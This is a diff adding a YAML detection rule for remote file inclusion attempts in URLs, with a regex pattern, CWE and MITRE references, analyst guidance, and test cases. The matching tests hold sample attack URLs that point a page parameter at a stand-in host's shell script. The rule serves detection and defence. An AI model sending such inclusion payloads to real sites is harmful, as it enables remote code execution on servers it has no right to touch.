@@ -1,0 +1,21 @@
+id: rfi
+name: Remote file inclusion
+author: sensei0x01
+severity: high
+owasp: [A05]
+cwe: 98
+mitre: [T1190]
+where: [url]
+meaning: Someone tried to make the site load a script from another server.
+next_step: Look for outbound web requests from the server to the address in the parameter.
+
+patterns:
+  - '[?&](?:file|page|include|inc|path|template|tpl|doc|load|module|lang|dir)=(?:https?|ftp)://'
+
+tests:
+  match:
+    - '/index.php?page=http://evil.example/shell.txt'
+    - '/?template=ftp://evil.example/a'
+  ignore:
+    - '/login?next=https://shop.example/cart'
+    - '/index.php?page=about'
